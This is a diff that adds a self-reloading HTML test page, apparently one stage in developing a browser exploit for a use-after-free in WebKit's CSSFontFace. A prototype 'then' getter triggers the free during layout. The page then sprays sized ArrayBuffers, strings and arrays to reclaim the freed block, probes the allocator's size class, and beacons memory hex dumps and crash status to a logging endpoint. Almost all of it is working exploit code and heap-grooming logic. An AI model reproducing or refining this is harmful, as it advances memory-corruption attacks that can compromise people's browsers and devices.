@@ -1,0 +1,296 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>V984 - FontFace: clean tail gate (zero allocations between free and tail) + size-class oracle</title>
+<style>
+  body { background:#0b0e14; color:#d7e0ea; font-family:ui-monospace,Menlo,monospace; padding:14px; }
+  h1 { color:#58a6ff; font-size:15px; margin:0 0 6px; }
+  p  { color:#8b949e; font-size:12px; margin:4px 0 10px; line-height:1.55; }
+  pre { font-size:12px; white-space:pre-wrap; }
+  code { color:#c9d1d9; background:#21262d; padding:1px 5px; border-radius:4px; }
+  .key { border-left:3px solid #d29922; padding-left:8px; }
+  .stop { border-left:3px solid #f85149; padding-left:8px; }
+</style>
+</head>
+<body>
+<h1>V984 - clean tail gate: nothing allocated between the free and m_timeoutTimer.stop()</h1>
+
+<p class="key">
+<b>Why V984:</b> V975/V983 emitted a <b>synchronous XHR beacon inside the getter, between the free and the
+tail</b>. That XHR allocates heavily and can itself reuse the freed block, so every previous "the reclaim
+crashed / survived" conclusion is contaminated. V984 removes <b>all</b> allocations from the window: the
+only thing that happens after the free is <b>one</b> reclaim allocation (or none), then the getter returns
+and the tail runs.
+<br><br>
+<b>The decisive question:</b> does the freed block survive <code>setStatus</code>'s tail with <b>no</b>
+reclaim (<code>mode=none</code>)? If yes, the wall is only "do not clobber the timer fields". If no, the
+tail is fatal on freed memory itself and only a live <code>CSSFontFace</code> can ever survive.
+<br><br>
+<b>Size-class oracle:</b> if a single <code>ArrayBuffer(N)</code> reclaims the block, the tail dies
+(zeroed timer pointers). If it does not reclaim, the block is untouched and the run completes. So
+<b>CRASH = N is the CSSFontFace class</b>; SURVIVE+zero = wrong class. This measures the real
+<code>sizeof(CSSFontFace)</code> on 14.20 instead of guessing 176 vs 192.
+<br><br>
+<b>Modes</b> (<code>&amp;mode=</code> forces, otherwise auto-rotates):
+<code>none</code> | <code>face1</code> (one live face, must survive + flip) |
+<code>ab160</code> <code>ab176</code> <code>ab192</code> <code>ab208</code> <code>ab224</code> |
+<code>str176</code> (192B non-zeroing string) | <code>arr</code> (holey array) |
+<code>u8</code> (Uint8Array(192)).
+<code>&amp;arm=0</code> control. No beacon is emitted inside the window.
+</p>
+
+<pre id="out">starting...</pre>
+
+<script>
+'use strict';
+
+var SEEK = location.pathname;
+var RUN = 'r' + Date.now().toString(36) + '-' + Math.random().toString(36).slice(2, 7);
+var Q = function (k, d) { var m = location.search.match(new RegExp('[?&]' + k + '=(\\d+)')); return m ? parseInt(m[1], 10) : d; };
+var SPRAY = Math.min(Math.max(Q('n', 1), 1), 64);
+var ARM = location.search.indexOf('arm=0') < 0;
+var STOP = location.search.indexOf('stop=1') >= 0;
+var MAXLOADS = Math.min(Math.max(Q('maxloads', 8), 4), 40);
+var KSUF = Date.now().toString(36).slice(-5) + Math.random().toString(36).slice(2, 5);
+var FAMILY = 'v984v' + KSUF;
+var KFAMPREFIX = 'v984k' + KSUF;
+var MODE = ARM ? 'a' : 'b';
+var MODES = ['none', 'face1', 'ab176', 'ab192', 'ab208', 'ab160', 'ab224', 'str176', 'u8', 'arr'];
+var RFORCE = (location.search.match(/mode=(none|face1|ab160|ab176|ab192|ab208|ab224|str176|u8|arr)/) || [])[1] || null;
+
+function lsGet(k) { try { return window.localStorage.getItem('v984_' + k); } catch (e) { return null; } }
+function lsSet(k, v) { try { window.localStorage.setItem('v984_' + k, String(v)); } catch (e) {} }
+function lsDel(k) { try { window.localStorage.removeItem('v984_' + k); } catch (e) {} }
+
+var midx = parseInt(lsGet('midx') || '0', 10);
+if (isNaN(midx) || midx < 0) midx = 0;
+var RMODE = RFORCE || (ARM ? MODES[midx % MODES.length] : 'none');
+
+function bks(tag, body) {
+  var u = '/beacon/V984-' + tag + '?d=' +
+          encodeURIComponent(String(body == null ? '' : body).slice(0, 460)) +
+          '&run=' + encodeURIComponent(RUN) + '&t=' + Date.now() + '&s=1';
+  try { var x = new XMLHttpRequest(); x.open('GET', u, false); x.send(null); }
+  catch (e) { try { var i = new Image(); i.src = u; } catch (e2) {} }
+}
+
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+function errOf(e) { return e ? String(e.name || 'Error') + ':' + String(e.message || '').slice(0, 80) : 'none'; }
+function reloadSoon(ms) {
+  if (STOP) { bks('STOPPED', 'no reload (stop=1)'); return; }
+  setTimeout(function () {
+    location.href = SEEK + '?op=auto&n=' + SPRAY + '&maxloads=' + MAXLOADS +
+                    (ARM ? '' : '&arm=0') + (RFORCE ? '&mode=' + RFORCE : '') + '&r=' + Date.now();
+  }, ms);
+}
+
+var RECLAIM = [], TRIG_FIRED = 0, LIVE_TRIGGER = false, RULE = null, FACE = null;
+
+function findCssFace(family) {
+  try {
+    var it = document.fonts.values(), e;
+    while (!(e = it.next()).done) {
+      if (String(e.value.family).replace(/['"]/g, '') === family) return e.value;
+    }
+  } catch (e2) {}
+  return null;
+}
+
+/* ONE allocation, chosen by mode. Must not emit beacons and must not force layout. */
+function doReclaim() {
+  var o, i;
+  for (i = 0; i < SPRAY; i++) {
+    try {
+      if (RMODE === 'none') {
+        break;
+      } else if (RMODE === 'face1') {
+        o = new FontFace(KFAMPREFIX + i, 'local("Nope' + KSUF + i + '")');
+        document.fonts.add(o);
+      } else if (RMODE === 'ab160') {
+        o = new ArrayBuffer(160);
+      } else if (RMODE === 'ab176') {
+        o = new ArrayBuffer(176);
+      } else if (RMODE === 'ab192') {
+        o = new ArrayBuffer(192);
+      } else if (RMODE === 'ab208') {
+        o = new ArrayBuffer(208);
+      } else if (RMODE === 'ab224') {
+        o = new ArrayBuffer(224);
+      } else if (RMODE === 'u8') {
+        o = new Uint8Array(192);
+      } else if (RMODE === 'str176') {
+        o = new Array(177).join('A');          /* exactly 176 chars -> 192B StringImpl */
+      } else if (RMODE === 'arr') {
+        o = [];                                 /* holey array, grown to capacity */
+        for (var j = 0; j < 16; j++) o.push(j + 0.5);
+      }
+      RECLAIM.push(o);
+    } catch (e) { RECLAIM.push('ERR:' + errOf(e)); break; }
+  }
+}
+
+function installGetter() {
+  try {
+    Object.defineProperty(FontFace.prototype, 'then', {
+      get: function () {
+        if (!LIVE_TRIGGER) return undefined;
+        TRIG_FIRED++;
+        if (TRIG_FIRED > 1) return undefined;
+        if (!ARM) return undefined;
+        /* beacon BEFORE the free: this allocation is harmless */
+        bks('V984-ENTER', 'mode=' + RMODE + ',spray=' + SPRAY + ',m=' + MODE);
+        try {
+          try { RULE.style.setProperty('font-weight', 'bold'); } catch (eR) {}
+          document.body.offsetHeight;            /* <-- the free happens inside this layout */
+          /* ---------- window: NO beacons, NO layout, ONE allocation ---------- */
+          doReclaim();
+          /* ---------- end window: getter returns, setStatus tail runs ---------- */
+        } catch (e) { /* swallow: no beacon here either */ }
+        return undefined;
+      },
+      configurable: true
+    });
+  } catch (e) { bks('ERR', 'defineProperty:' + errOf(e)); }
+}
+
+function viewOf(o) {
+  try {
+    if (o instanceof ArrayBuffer) return new Uint8Array(o);
+    if (o && o.buffer instanceof ArrayBuffer) return o;
+  } catch (e) {}
+  return null;
+}
+
+function scanReclaim() {
+  var n = RECLAIM.length, i, j, v, nz, rows = [], wb = -1, wbIdx = -1;
+  for (i = 0; i < n; i++) {
+    v = viewOf(RECLAIM[i]);
+    if (!v) continue;
+    nz = 0;
+    for (j = 0; j < v.length; j++) {
+      if (v[j] !== 0) { nz++; if (wb < 0 && (v[j] === 3 || v[j] === 4)) { wb = j; wbIdx = i; } }
+    }
+    if (nz > 0) rows.push(i + ':len=' + v.length + ':nz=' + nz);
+  }
+  bks('V984-SCAN', 'mode=' + RMODE + ',n=' + n + ',wb=' + wb + ',wbIdx=' + wbIdx +
+      ',rows=' + rows.slice(0, 6).join('|').slice(0, 200) + ',m=' + MODE);
+  if (wb >= 0) {
+    var pv = viewOf(RECLAIM[wbIdx]), hex = '', k;
+    for (k = 0; k < Math.min(224, pv.length); k++) hex += ('0' + pv[k].toString(16)).slice(-2);
+    bks('V984-WRITEBACK', 'mode=' + RMODE + ',off=' + wb + ',idx=' + wbIdx + ',hex=' + hex);
+  }
+}
+
+function scanFaces() {
+  var hits = [], total = 0;
+  try {
+    var it = document.fonts.values(), e;
+    while (!(e = it.next()).done) {
+      var f = e.value, fam = String(f.family).replace(/['"]/g, '');
+      if (fam.indexOf(KFAMPREFIX) !== 0) continue;
+      total++;
+      var s = String(f.status);
+      if (s !== 'unloaded' && s !== 'loading') hits.push(fam.slice(-6) + ':' + s);
+    }
+  } catch (e2) { bks('FSCANERR', errOf(e2)); }
+  bks('V984-FACESCAN', 'mode=' + RMODE + ',k=' + total + ',hits=' + hits.length +
+      ',list=' + hits.slice(0, 8).join('|') + ',victim=' + (FACE ? FACE.status : '?') + ',m=' + MODE);
+}
+
+function triesOf() { var t = parseInt(lsGet('tries') || '0', 10); return isNaN(t) ? 0 : t; }
+function bumpTry() { var t = triesOf() + 1; lsSet('tries', t); return t; }
+
+function main() {
+  if (location.search.indexOf('reset=1') >= 0) {
+    lsDel('pending'); lsDel('loads'); lsDel('tries'); lsDel('phase'); lsDel('midx');
+    bks('RESET', 'cleared,m=' + MODE + ',mode=' + RMODE);
+    say('cleared. reopening in 1.5s...');
+    setTimeout(function () {
+      location.href = SEEK + '?op=auto&n=' + SPRAY + '&maxloads=' + MAXLOADS +
+                      (ARM ? '' : '&arm=0') + (RFORCE ? '&mode=' + RFORCE : '') + '&r=' + Date.now();
+    }, 1500);
+    return;
+  }
+
+  var loads = parseInt(lsGet('loads') || '0', 10) + 1;
+  lsSet('loads', loads);
+  if (loads > MAXLOADS) {
+    lsSet('phase', 'done');
+    bks('GIVEUP', 'loads=' + loads + ',mode=' + RMODE + ',m=' + MODE);
+    say('give up (phase=done) - reset with ?reset=1');
+    return;
+  }
+
+  var pend = lsGet('pending');
+  if (pend) {
+    lsDel('pending');
+    bks('CRASH', 'pending=' + pend + ',try=' + triesOf() + ',load=' + loads + ',m=' + MODE);
+    say('CRASH pending=' + pend);
+    reloadSoon(4000); return;
+  }
+  if (lsGet('phase') === 'done') { say('done. reset with ?reset=1'); bks('ALREADY', 'done,m=' + MODE); return; }
+
+  var tryN = bumpTry();
+  lsSet('midx', midx + 1);
+  bks('ENV', 'n=' + SPRAY + ',arm=' + (ARM ? 1 : 0) + ',try=' + tryN + ',load=' + loads +
+      ',mode=' + RMODE + ',devMs=' + Date.now() + ',ua=' + navigator.userAgent.slice(0, 90));
+  bks('BOOT', 'load=' + loads + ',try=' + tryN + ',family=' + FAMILY + ',mode=' + RMODE + ',m=' + MODE);
+
+  var st = document.createElement('style');
+  st.id = 'v984style';
+  st.textContent = "@font-face { font-family: '" + FAMILY + "'; src: local('Arial'); }";
+  document.head.appendChild(st);
+  document.body.offsetHeight;
+  try { RULE = st.sheet.cssRules[0]; } catch (e) {}
+  FACE = findCssFace(FAMILY);
+  if (!FACE || !RULE) { bks('ERR', 'NO-FACE stage=0'); reloadSoon(4000); return; }
+  bks('SETUP', 'family=' + FAMILY + ',status=' + FACE.status + ',rule=' + (RULE ? 'yes' : 'no') + ',m=' + MODE);
+
+  installGetter();
+
+  lsSet('pending', 'v984:' + RMODE + ':try=' + tryN + ':devMs=' + Date.now());
+  bks('LOADPRE', 'eager-loaded-access then face.load');
+
+  var p;
+  try {
+    var eager = FACE.loaded;
+    bks('EAGER', 'face.loaded accessed,type=' + (eager && eager.constructor ? eager.constructor.name : typeof eager));
+    LIVE_TRIGGER = true;
+    p = FACE.load();
+    LIVE_TRIGGER = false;
+  } catch (e) {
+    LIVE_TRIGGER = false;
+    lsDel('pending'); bks('LOADERR', errOf(e)); reloadSoon(4000); return;
+  }
+
+  var SCANNED = false;
+  function after() {
+    if (SCANNED) return;
+    SCANNED = true;
+    try {
+      bks('V984-SURVIVED', 'try=' + tryN + ',trig=' + TRIG_FIRED + ',mode=' + RMODE + ',m=' + MODE);
+      say('survived mode=' + RMODE + ' trig=' + TRIG_FIRED);
+      try { scanReclaim(); } catch (e1) { bks('SCANERR', errOf(e1)); }
+      try { if (RMODE === 'face1') scanFaces(); } catch (e2) { bks('FSCANERR', errOf(e2)); }
+      try { delete FontFace.prototype.then; } catch (e3) {}
+      setTimeout(function () {
+        lsDel('pending');
+        bks('RELEASED', 'pending cleared after grace,mode=' + RMODE + ',m=' + MODE);
+        reloadSoon(300);
+      }, 2500);
+    } catch (e) {
+      bks('FATAL', errOf(e)); lsDel('pending'); reloadSoon(4000);
+    }
+  }
+
+  try { p.then(after, after); } catch (e) { try { p.then(after)['catch'](after); } catch (e2) { after(); } }
+}
+
+try { main(); } catch (e) { bks('FATAL', String(e && (e.message || e)).slice(0, 200)); say('FATAL ' + e); }
+</script>
+</body>
+</html>
